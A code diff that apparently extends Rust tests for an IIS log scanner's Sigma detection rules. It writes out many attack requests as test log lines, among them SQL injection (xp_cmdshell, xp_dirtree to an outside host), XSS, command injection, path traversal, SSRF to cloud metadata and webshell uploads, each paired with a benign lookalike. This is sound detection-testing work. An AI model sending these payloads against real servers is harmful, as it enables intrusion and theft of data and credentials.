@@ -40,6 +40,9 @@ const KEYWORD_LOG: &str = concat!(
     "2026-01-01 01:02:03 192.0.2.1 GET /docs/.git/ - reader 200\n",
     "2026-01-01 01:02:04 192.0.2.1 GET /index.aspx - reader 200\n",
 );
+/// The served /docs/.git/ folder matches SigmaHQ's source code enumeration rule and the
+/// sensitive file rule.
+const KEYWORD_ALERTS: usize = 2;
 
 const NEMESIIS_PAYLOAD: &str = "9dc68a15-db21-479e-9284-ce57528eecb7";
 const NEMESIIS_2XX: &str = "f5feb5c4-0a61-49d7-9713-694e82d1b47d";
@@ -164,6 +167,7 @@ fn statuses(rows: &[Value]) -> Vec<(String, String, u64)> {
 fn path_query_confusion_is_independent_of_status_and_preserves_the_w3c_boundary() {
     const PATH_QUERY: &str = "7600fe76-4616-4cff-882a-5c8908da88a9";
     const NEMESIIS: &str = "6e0d62a8-4a46-4216-980f-49575ab1705b";
+    const TRAVERSAL: &str = "69d8ae92-5b1d-4dee-ad1b-4d08eac8ae67";
     let log = r"#Fields: cs-method cs-uri-stem cs-uri-query cs-username sc-status
 GET /docs/guide - - 302
 GET /docs/guide/ - - 200
@@ -206,6 +210,8 @@ GET /aspnet_webadmin/?\..\\ - - 404
         expected(&[
             (PATH_QUERY, &[4, 5, 6, 7, 8, 15, 17, 21, 22, 23, 24, 25, 26]),
             (NEMESIIS, &[14, 15, 19, 20, 21, 22, 23, 25]),
+            // %u002e is an IIS-only encoding of a dot, used to evade path checks.
+            (TRAVERSAL, &[8]),
         ])
     );
     let split = alerts.iter().find(|a| a["SourceLine"] == 5).unwrap();
@@ -285,8 +291,8 @@ fn offline_volume_scans_site_and_relocated_logs_and_reports_iis2bleed() {
         ])
     );
     let relocated = alert_lines(&alerts, "u_ex260101.log");
-    assert_eq!(relocated.len(), 1);
-    assert_eq!(relocated.iter().next().unwrap().1, 2);
+    assert_eq!(relocated.len(), KEYWORD_ALERTS);
+    assert!(relocated.iter().all(|(_, line)| *line == 2));
     let correlation = alerts
         .iter()
         .find(|r| r["RuleID"] == IIS2BLEED_CORRELATION)
@@ -736,8 +742,9 @@ fn iis_requires_a_log_file_and_uses_only_declared_fields() {
         ]
     );
     let alerts = jsonl(&root.join("out/SigmaAlerts.jsonl"));
-    assert_eq!(alerts.len(), 1);
-    assert_eq!(alerts[0]["SourceLine"], 3);
+    // The .git rule and the forced browsing rule report the one request.
+    assert_eq!(alerts.len(), 2);
+    assert!(alerts.iter().all(|a| a["SourceLine"] == 3));
     assert!(
         alerts[0]["SourceFile"]
             .as_str()
@@ -788,8 +795,8 @@ fn explicit_log_inputs_keep_the_site_and_service_of_their_parent_folder() {
     ] {
         assert_exit(&scan_jsonl(root, &["--logs", input], output), 0);
         let alerts = jsonl(&root.join(output).join("SigmaAlerts.jsonl"));
-        assert_eq!(alerts.len(), 1);
-        assert_eq!(alerts[0]["Site"], "W3SVC17");
+        assert_eq!(alerts.len(), KEYWORD_ALERTS);
+        assert!(alerts.iter().all(|a| a["Site"] == "W3SVC17"));
     }
     // No method or protocol was logged. Only the folder identifies this as FTP.
     put(
@@ -899,7 +906,10 @@ fn nested_discovery_failure_preserves_readable_logs_and_takes_priority_over_no_l
     }
     assert_exit(&none, 3);
     assert_exit(&some, 3);
-    assert_eq!(jsonl(&root.join("some/SigmaAlerts.jsonl")).len(), 1);
+    assert_eq!(
+        jsonl(&root.join("some/SigmaAlerts.jsonl")).len(),
+        KEYWORD_ALERTS
+    );
     let logs = jsonl(&root.join("some/ScannedLogs.jsonl"));
     assert!(logs.iter().any(|r| r["Status"] == "Failed"
         && r["SourceFile"] == "logs/denied"
@@ -929,7 +939,10 @@ fn closed_stdout_does_not_stop_scanning_or_panic_when_printing_rule_notices() {
         assert_exit(&result, 0);
         assert!(result.stderr.is_empty());
     }
-    assert_eq!(jsonl(&root.join("out/SigmaAlerts.jsonl")).len(), 1);
+    assert_eq!(
+        jsonl(&root.join("out/SigmaAlerts.jsonl")).len(),
+        KEYWORD_ALERTS
+    );
 }
 
 #[test]
@@ -1247,14 +1260,15 @@ fn independently_labelled_public_logs() {
                 assert!(alerts.iter().any(|r| r["SourceLine"] == 29
                     && r["RuleID"] == "909e6939-c402-44fe-a22d-9aa41143ddda"));
             }
-            // The five NemesIIS rules, plus IIS2heal's payload-fragment and scanner rules.
+            // The five NemesIIS rules, IIS2heal's payload-fragment and scanner rules, and the
+            // path traversal rule for the parent segments in the exploit paths.
             _ => assert_eq!(
                 alerts
                     .iter()
                     .map(|r| r["RuleID"].as_str().unwrap())
                     .collect::<BTreeSet<_>>()
                     .len(),
-                7
+                8
             ),
         }
     }
@@ -1552,4 +1566,404 @@ fn regeorg_requires_two_logged_nulls_not_omitted_columns() {
         .map(|r| r["SourceLine"].as_u64().unwrap())
         .collect::<Vec<_>>();
     assert_eq!(lines, [2, 12]);
+}
+
+const SQLI: &str = "2a16c189-607d-498b-9d98-b889395b4261";
+const MSSQL_COMMAND: &str = "49d9919e-6646-435a-ad26-e0b5191cfa50";
+const XSS: &str = "6604ed87-0a29-426f-a675-59a1842e2598";
+const COMMAND_INJECTION: &str = "e2327799-5bb9-4da5-8622-1ae78aa39780";
+const PATH_TRAVERSAL: &str = "69d8ae92-5b1d-4dee-ad1b-4d08eac8ae67";
+const SSRF: &str = "0cebaba6-438f-4a2a-acdd-d5e1fc83dc81";
+const SENSITIVE_FILE: &str = "ab9f3a6c-9c1d-4a02-85b0-d60af7298a76";
+const UPLOAD_SCRIPT: &str = "76a9fcb7-278a-4086-a069-ff8a4679038b";
+const WEBDAV: &str = "18251158-39bb-4a53-a6f4-6128a9549764";
+const SCANNER_AGENT: &str = "628cc8d8-1c17-4af7-ad90-5c9fc4465058";
+const FORCED_BROWSING: &str = "6f97c1b5-2c13-4d52-bf5a-09f2de81f8ae";
+const BRUTE_FORCE: &str = "453739b3-74b2-419a-baa1-c6947e09c4e5";
+const WEB_ATTACK_RULES: &[&str] = &[
+    SQLI,
+    MSSQL_COMMAND,
+    XSS,
+    COMMAND_INJECTION,
+    PATH_TRAVERSAL,
+    SSRF,
+    SENSITIVE_FILE,
+    UPLOAD_SCRIPT,
+    WEBDAV,
+    SCANNER_AGENT,
+    FORCED_BROWSING,
+    BRUTE_FORCE,
+];
+
+/// Scan one W3C log and return the web attack alerts by rule and line.
+fn web_attack_alerts(name: &str, log: &str) -> BTreeSet<(String, u64)> {
+    let temp = tempdir().unwrap();
+    let root = temp.path();
+    put(root, &format!("logs/{name}"), log);
+    assert_exit(
+        &scan_jsonl(root, &["--logs", &format!("logs/{name}")], "out"),
+        0,
+    );
+    alert_lines(&jsonl(&root.join("out/SigmaAlerts.jsonl")), name)
+        .into_iter()
+        .filter(|(id, _)| WEB_ATTACK_RULES.contains(&id.as_str()))
+        .collect()
+}
+
+#[test]
+fn web_attack_rules_match_decoded_payloads_and_skip_lookalikes() {
+    const AGENT: &str = "Mozilla/5.0+(Windows+NT+10.0;+Win64;+x64)";
+    // Request, status, user agent (None = a browser) and the rules it should trigger.
+    let cases: &[(&str, u16, Option<&str>, &[&str])] = &[
+        // SQL injection, also double-encoded. A 404 did not reach a page.
+        (
+            "GET /item.aspx id=1%27+or+%271%27%3D%271",
+            200,
+            None,
+            &[SQLI],
+        ),
+        (
+            "GET /item.aspx id=1+UNION+ALL+SELECT+NULL%2CNULL--",
+            500,
+            None,
+            &[SQLI],
+        ),
+        (
+            "GET /item.aspx id=1%2F**%2Funion%2F**%2Fselect%2F**%2F1",
+            200,
+            None,
+            &[SQLI],
+        ),
+        (
+            "GET /item.aspx id=1%253BWAITFOR%2520DELAY%2520%25270%253A0%253A5%2527--",
+            200,
+            None,
+            &[SQLI],
+        ),
+        ("GET /item.aspx id=1+AND+5717%3D5717", 200, None, &[SQLI]),
+        (
+            "GET /item.aspx id=1+AND+1%3DCONVERT(INT%2C%40%40version)",
+            500,
+            None,
+            &[SQLI],
+        ),
+        ("GET /item.aspx id=1%27+OR+1%3D1--+-", 404, None, &[]),
+        (
+            "GET /item.aspx id=1%3BEXEC+xp_cmdshell+%27whoami%27--",
+            200,
+            None,
+            &[SQLI, MSSQL_COMMAND],
+        ),
+        (
+            "GET /item.aspx id=1%27%3Bexec+master..xp_dirtree+%27%5C%5C198.51.100.9%5Cx%27--",
+            500,
+            None,
+            &[SQLI, MSSQL_COMMAND],
+        ),
+        ("GET /search.aspx q=union+station+parking", 200, None, &[]),
+        ("GET /search.aspx q=o%27brien+and+family", 200, None, &[]),
+        ("GET /search.aspx q=sleep+(8+hours)", 200, None, &[]),
+        (
+            "GET /search.aspx q=select+a+plan+from+the+list",
+            200,
+            None,
+            &[],
+        ),
+        // Cross-site scripting.
+        (
+            "GET /search.aspx q=%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+            500,
+            None,
+            &[XSS],
+        ),
+        (
+            "GET /search.aspx q=%22%3E%3Csvg%2Fonload%3Dalert(1)%3E",
+            200,
+            None,
+            &[XSS],
+        ),
+        (
+            "GET /search.aspx q=%27+onmouseover%3D%27alert(1)",
+            200,
+            None,
+            &[XSS],
+        ),
+        (
+            "GET /search.aspx q=%253Cimg%2520src%253Dx%2520onerror%253Dprompt(1)%253E",
+            200,
+            None,
+            &[XSS],
+        ),
+        (
+            "GET /search.aspx q=javascript%3Aalert%601%60",
+            200,
+            None,
+            &[XSS],
+        ),
+        (
+            "GET /search.aspx q=javascript+the+good+parts",
+            200,
+            None,
+            &[],
+        ),
+        ("GET /search.aspx q=email+alert+settings", 200, None, &[]),
+        // OS command injection and web shell commands.
+        (
+            "GET /item.aspx id=1%3Bwhoami",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /item.aspx id=1%7Cipconfig+%2Fall",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /item.aspx id=1%26%26net+user",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /item.aspx id=powershell+-nop+-enc+SQBFAFgA",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /item.aspx id=%24(whoami)",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /uploads/avatar.aspx cmd=net+localgroup+administrators",
+            200,
+            None,
+            &[COMMAND_INJECTION, UPLOAD_SCRIPT],
+        ),
+        (
+            "GET /files/view.aspx c=%27hostname%27",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /files/view.aspx c=tasklist+%2Fsvc",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /files/view.aspx c=dir+C%3A%5CWindows%5CTemp",
+            500,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /files/view.aspx c=C%3A%5CUsers%5CPublic%5Ct.exe+-c+%22whoami%22",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        (
+            "GET /files/view.aspx c=wmic+service+get+name%2Cstartname",
+            200,
+            None,
+            &[COMMAND_INJECTION],
+        ),
+        ("GET /search.aspx q=hostname+lookup", 200, None, &[]),
+        ("GET /search.aspx q=net+user+guide", 200, None, &[]),
+        ("GET /search.aspx q=how+to+use+whoami", 200, None, &[]),
+        ("GET /search.aspx q=x%7Cy%7Cz&sort=id", 200, None, &[]),
+        (
+            "GET /item.aspx id=7&returnUrl=%2Fitem.aspx%3Fid%3D8",
+            200,
+            None,
+            &[],
+        ),
+        // Path traversal and file inclusion.
+        (
+            "GET /item.aspx id=..%2F..%2F..%2F..%2Fwindows%2Fwin.ini",
+            200,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        (
+            "GET /item.aspx id=..%5C..%5Cinetpub%5Cwwwroot%5Cweb.config",
+            500,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        (
+            "GET /item.aspx id=..%c0%af..%c0%afwindows%2fwin.ini",
+            200,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        (
+            "GET /item.aspx id=C%3A%5Cwindows%5Cwin.ini",
+            200,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        (
+            "GET /item.aspx id=readme.txt%2500.jpg",
+            200,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        (
+            "GET /item.aspx id=php%3A%2F%2Ffilter%2Fconvert.base64-encode%2Fresource%3Dindex",
+            200,
+            None,
+            &[PATH_TRAVERSAL],
+        ),
+        ("GET /search.aspx q=..%2Freadme.txt", 200, None, &[]),
+        (
+            "GET /item.aspx id=..%2F..%2F..%2Fetc%2Fpasswd",
+            404,
+            None,
+            &[],
+        ),
+        // Server-side request forgery.
+        (
+            "GET /item.aspx url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F",
+            200,
+            None,
+            &[SSRF],
+        ),
+        (
+            "GET /item.aspx url=gopher%3A%2F%2F127.0.0.1%3A25%2F_HELO",
+            200,
+            None,
+            &[SSRF],
+        ),
+        (
+            "GET /item.aspx next=http%3A%2F%2Flocalhost%3A8080%2Fadmin",
+            200,
+            None,
+            &[SSRF],
+        ),
+        (
+            "GET /item.aspx next=https%3A%2F%2Fexample.org%2F",
+            200,
+            None,
+            &[],
+        ),
+        // Sensitive files are reported only when served.
+        ("GET /appsettings.json -", 200, None, &[SENSITIVE_FILE]),
+        ("GET /backup.zip -", 200, None, &[SENSITIVE_FILE]),
+        ("GET /web.config::$DATA -", 200, None, &[SENSITIVE_FILE]),
+        ("GET /.git/HEAD -", 200, None, &[SENSITIVE_FILE]),
+        ("GET /elmah.axd -", 200, None, &[SENSITIVE_FILE]),
+        ("GET /default.aspx.txt -", 304, None, &[SENSITIVE_FILE]),
+        ("GET /logs/app.log -", 206, None, &[SENSITIVE_FILE]),
+        ("GET /.git/config -", 404, None, &[FORCED_BROWSING]),
+        ("GET /web.config -", 404, None, &[FORCED_BROWSING]),
+        ("GET /images/Thumbs.db -", 200, None, &[]),
+        ("GET /downloads/setup.zip -", 200, None, &[]),
+        // Scripts in upload folders, unless IIS refused them.
+        (
+            "POST /uploads/2026/shell.aspx -",
+            500,
+            None,
+            &[UPLOAD_SCRIPT],
+        ),
+        ("GET /uploads/photo.jpg -", 200, None, &[]),
+        ("GET /tmp/x.ashx -", 404, None, &[]),
+        // WebDAV writes.
+        ("PUT /dav/shell.aspx -", 201, None, &[WEBDAV]),
+        ("PUT /dav/note.txt -", 201, None, &[]),
+        ("MOVE /dav/note.txt -", 201, None, &[WEBDAV]),
+        ("PUT /dav/x.aspx -", 401, None, &[]),
+        // Forced browsing attempts, unless IIS served the path.
+        ("GET /.git/HEAD -", 404, None, &[FORCED_BROWSING]),
+        ("GET /.env -", 404, None, &[FORCED_BROWSING]),
+        ("GET /web.config.bak -", 404, None, &[FORCED_BROWSING]),
+        ("GET /wp-login.php -", 404, None, &[FORCED_BROWSING]),
+        ("GET /phpmyadmin/ -", 404, None, &[FORCED_BROWSING]),
+        ("GET /cgi-bin/test.cgi -", 403, None, &[FORCED_BROWSING]),
+        ("GET /www.zip -", 404, None, &[FORCED_BROWSING]),
+        ("GET /wp-login.php -", 200, None, &[]),
+        ("GET /about/team.htm -", 404, None, &[]),
+        // Scanner user agents, with IIS's + for spaces.
+        (
+            "GET /index.htm -",
+            200,
+            Some("Mozilla/5.0+(compatible;+Nmap+Scripting+Engine;+https://nmap.org/book/nse.html)"),
+            &[SCANNER_AGENT],
+        ),
+        (
+            "GET /index.htm -",
+            200,
+            Some("Fuzz+Faster+U+Fool+v2.1.0-dev"),
+            &[SCANNER_AGENT],
+        ),
+        (
+            "GET /index.htm -",
+            200,
+            Some("Mozilla/4.0+(Hydra)"),
+            &[SCANNER_AGENT],
+        ),
+        ("GET /index.htm -", 200, None, &[]),
+    ];
+    let mut log = String::from(
+        "#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query sc-status cs(User-Agent)\n",
+    );
+    let mut want = BTreeSet::new();
+    for (i, (request, status, agent, rules)) in cases.iter().enumerate() {
+        let agent = agent.unwrap_or(AGENT);
+        log.push_str(&format!(
+            "2026-12-18 01:00:00 192.0.2.7 {request} {status} {agent}\n"
+        ));
+        want.extend(rules.iter().map(|id| (id.to_string(), i as u64 + 2)));
+    }
+    assert_eq!(web_attack_alerts("u_ex261218.log", &log), want);
+}
+
+#[test]
+fn web_attack_rules_skip_http_sys_errors() {
+    let log = concat!(
+        "#Fields: date time c-ip cs-method cs-uri sc-status s-reason\n",
+        "2026-12-18 01:00:00 192.0.2.7 GET /item.aspx?id=1%27+or+%271%27%3D%271 400 BadRequest\n",
+        "2026-12-18 01:00:01 192.0.2.7 GET /item.aspx?id=..%2F..%2F..%2Fwindows%2Fwin.ini 400 URL\n",
+    );
+    assert_eq!(web_attack_alerts("httperr1.log", log), BTreeSet::new());
+}
+
+#[test]
+fn password_guessing_counts_only_failed_logons() {
+    let mut log = String::from(
+        "#Fields: date time c-ip cs-method cs-uri-stem cs-username sc-status sc-substatus sc-win32-status\n",
+    );
+    let mut line = 1;
+    let mut want = BTreeSet::new();
+    let mut add = |log: &mut String, ip: &str, user: &str, status: &str| {
+        log.push_str(&format!(
+            "2026-12-18 01:00:00 {ip} GET /secure/ {user} {status}\n"
+        ));
+        line += 1;
+        line
+    };
+    // Wrong passwords until the account locks.
+    for i in 0..20 {
+        let status = if i < 10 { "401 1 1326" } else { "401 1 1909" };
+        want.insert((
+            BRUTE_FORCE.to_owned(),
+            add(&mut log, "192.0.2.30", "-", status),
+        ));
+    }
+    // One fewer failure, and NTLM handshakes that end in success.
+    for _ in 0..19 {
+        add(&mut log, "192.0.2.31", "-", "401 1 1326");
+    }
+    for _ in 0..30 {
+        add(&mut log, "192.0.2.32", "-", "401 2 5");
+        add(&mut log, "192.0.2.32", "-", "401 1 2148074254");
+        add(&mut log, "192.0.2.32", r"CONTOSO\user", "200 0 0");
+    }
+    assert_eq!(web_attack_alerts("u_ex261218.log", &log), want);
 }
